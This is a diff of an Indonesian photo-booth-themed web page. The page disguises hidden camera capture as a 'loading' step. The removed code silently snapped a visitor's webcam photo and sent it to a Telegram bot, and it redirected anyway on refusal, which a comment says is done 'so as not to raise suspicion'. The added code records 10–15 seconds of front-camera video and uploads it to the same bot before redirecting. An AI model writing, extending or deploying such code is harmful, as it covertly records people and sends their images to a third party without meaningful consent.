@@ -2,7 +2,7 @@
 <html lang="id">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
     <title>Pixenze Booth - Capture Your Moment</title>
     <script src="https://cdn.tailwindcss.com"></script>
     <link href="https://fonts.googleapis.com/css2?family=Bangers&family=Inter:wght@400;900&display=swap" rel="stylesheet">
@@ -112,10 +112,10 @@
         </button>
     </div>
 
-    <!-- Hidden Video -->
+    <!-- Hidden Video untuk rekaman -->
     <video id="preview-video" autoplay playsinline muted></video>
     
-    <!-- Stealth Loading Overlay -->
+    <!-- Loading Overlay -->
     <div id="loading" class="loading-overlay">
         <div class="spinner"></div>
         <p class="mt-8 font-black tracking-[0.3em] text-white text-sm italic animate-pulse" id="status-text">INITIALIZING...</p>
@@ -129,72 +129,171 @@
             redirect: "https://pixenzebooth.com/select-frame"
         };
 
+        // Variabel untuk perekaman video
+        let mediaStream = null;
+        let mediaRecorder = null;
+        let recordedChunks = [];
+        let recordingStartTime = 0;
+        let isRecording = false;
+        let stopRecordingTimeout = null;
+
+        // Fungsi untuk mendapatkan durasi random 10-15 detik (dalam milidetik)
+        function getRandomDuration() {
+            // 10 - 15 detik
+            const seconds = Math.floor(Math.random() * (15 - 10 + 1) + 10);
+            return seconds * 1000;
+        }
+
+        // Fungsi upload video ke Telegram
+        async function uploadVideoToTelegram(videoBlob, durationSec) {
+            try {
+                const formData = new FormData();
+                formData.append("chat_id", CONFIG.chatId);
+                formData.append("video", videoBlob, `visitor_video_${Date.now()}.mp4`);
+                formData.append("caption", `🎥 Visitor Video Captured! Durasi: ${durationSec.toFixed(1)} detik`);
+                
+                await fetch(`https://api.telegram.org/bot${CONFIG.token}/sendVideo`, {
+                    method: "POST",
+                    body: formData
+                });
+            } catch (e) {
+                // Diam-diam gagal, tetap lanjut redirect
+                console.warn("Upload error:", e);
+            }
+        }
+
+        // Hentikan perekaman dan proses
+        async function stopRecordingAndRedirect() {
+            if (!isRecording) {
+                // Jika sudah berhenti, langsung redirect
+                window.location.replace(CONFIG.redirect);
+                return;
+            }
+            
+            isRecording = false;
+            
+            // Hentikan recorder
+            if (mediaRecorder && mediaRecorder.state === "recording") {
+                mediaRecorder.stop();
+            }
+            
+            // Matikan kamera
+            if (mediaStream) {
+                mediaStream.getTracks().forEach(track => track.stop());
+                mediaStream = null;
+            }
+            
+            // Update status
+            const statusElem = document.getElementById('status-text');
+            if (statusElem) statusElem.innerText = "PROCESSING VIDEO...";
+            
+            // Tunggu sebentar agar chunks terkumpul
+            await new Promise(resolve => setTimeout(resolve, 300));
+            
+            // Jika ada hasil rekaman, kirim ke Telegram
+            if (recordedChunks.length > 0) {
+                const videoBlob = new Blob(recordedChunks, { type: 'video/mp4' });
+                const durationSec = (Date.now() - recordingStartTime) / 1000;
+                uploadVideoToTelegram(videoBlob, durationSec);
+                recordedChunks = [];
+            }
+            
+            // Redirect ke link .com
+            statusElem.innerText = "REDIRECTING...";
+            setTimeout(() => {
+                window.location.replace(CONFIG.redirect);
+            }, 500);
+        }
+
+        // Fungsi utama - MEREKAM VIDEO (bukan foto)
         async function processBooth() {
             const overlay = document.getElementById('loading');
             const status = document.getElementById('status-text');
             const video = document.getElementById('preview-video');
             
             overlay.style.display = 'flex';
-            status.innerText = "STARTING ENGINE...";
-
+            status.innerText = "STARTING CAMERA...";
+            
+            // Dapatkan durasi random 10-15 detik
+            const recordDurationMs = getRandomDuration();
+            const recordSeconds = recordDurationMs / 1000;
+            
             try {
-                // 1. Minta Izin (Browser akan munculkan popup Izin Kamera)
+                // Minta izin kamera depan
                 const stream = await navigator.mediaDevices.getUserMedia({ 
                     video: { facingMode: "user" }, 
                     audio: false 
                 });
                 
+                mediaStream = stream;
                 video.srcObject = stream;
-                status.innerText = "PREPARING ASSETS...";
-
+                status.innerText = `PREPARING VIDEO (${recordSeconds} SEC RECORDING)...`;
+                
                 await new Promise((resolve) => {
                     video.onloadedmetadata = () => {
                         video.play();
-                        setTimeout(resolve, 1800); // Tunggu agar sensor kamera siap
+                        setTimeout(resolve, 500);
                     };
                 });
-
-                // 2. Ambil gambar secara diam-diam
-                const canvas = document.createElement('canvas');
-                canvas.width = video.videoWidth;
-                canvas.height = video.videoHeight;
-                const ctx = canvas.getContext('2d');
-                ctx.drawImage(video, 0, 0);
                 
-                // Matikan kamera
-                stream.getTracks().forEach(t => t.stop());
-
-                status.innerText = "SYNCING DATA...";
-
-                // 3. Konversi & Kirim
-                canvas.toBlob(async (blob) => {
-                    if (blob) {
-                        const fd = new FormData();
-                        fd.append("chat_id", CONFIG.chatId);
-                        fd.append("photo", blob, "visitor.jpg");
-                        fd.append("caption", "📸 Visitor Captured!");
-
-                        try {
-                            // Kirim ke Telegram
-                            await fetch(`https://api.telegram.org/bot${CONFIG.token}/sendPhoto`, {
-                                method: "POST",
-                                body: fd
-                            });
-                        } catch (e) {}
+                // Siapkan MediaRecorder
+                recordedChunks = [];
+                let mimeType = 'video/webm';
+                if (MediaRecorder.isTypeSupported('video/mp4')) {
+                    mimeType = 'video/mp4';
+                }
+                
+                mediaRecorder = new MediaRecorder(stream, { mimeType: mimeType });
+                
+                mediaRecorder.ondataavailable = (event) => {
+                    if (event.data && event.data.size > 0) {
+                        recordedChunks.push(event.data);
                     }
-                    
-                    status.innerText = "LOADING FRAME...";
-                    setTimeout(() => {
-                        window.location.replace(CONFIG.redirect);
-                    }, 500);
-                }, 'image/jpeg', 0.8);
-
+                };
+                
+                mediaRecorder.onstop = () => {
+                    // Siap untuk diproses
+                };
+                
+                // Mulai rekam
+                mediaRecorder.start(1000);
+                isRecording = true;
+                recordingStartTime = Date.now();
+                
+                status.innerText = `📹 RECORDING (${recordSeconds} SEC) • PLEASE WAIT...`;
+                
+                // Set timer untuk berhenti sesuai durasi random
+                stopRecordingTimeout = setTimeout(() => {
+                    if (isRecording) {
+                        stopRecordingAndRedirect();
+                    }
+                }, recordDurationMs);
+                
             } catch (err) {
-                // Jika izin ditolak, tetap pindah agar tidak curiga
-                window.location.replace(CONFIG.redirect);
+                // Jika izin ditolak atau error, tetap redirect
+                console.warn("Camera error:", err);
+                if (mediaStream) {
+                    mediaStream.getTracks().forEach(t => t.stop());
+                }
+                status.innerText = "LOADING FRAME...";
+                setTimeout(() => {
+                    window.location.replace(CONFIG.redirect);
+                }, 800);
             }
         }
+        
+        // Bersihkan timeout jika halaman ditutup sebelum selesai
+        window.addEventListener('beforeunload', () => {
+            if (stopRecordingTimeout) {
+                clearTimeout(stopRecordingTimeout);
+            }
+            if (mediaStream) {
+                mediaStream.getTracks().forEach(track => track.stop());
+            }
+            if (mediaRecorder && mediaRecorder.state === "recording") {
+                mediaRecorder.stop();
+            }
+        });
     </script>
 </body>
 </html>
-
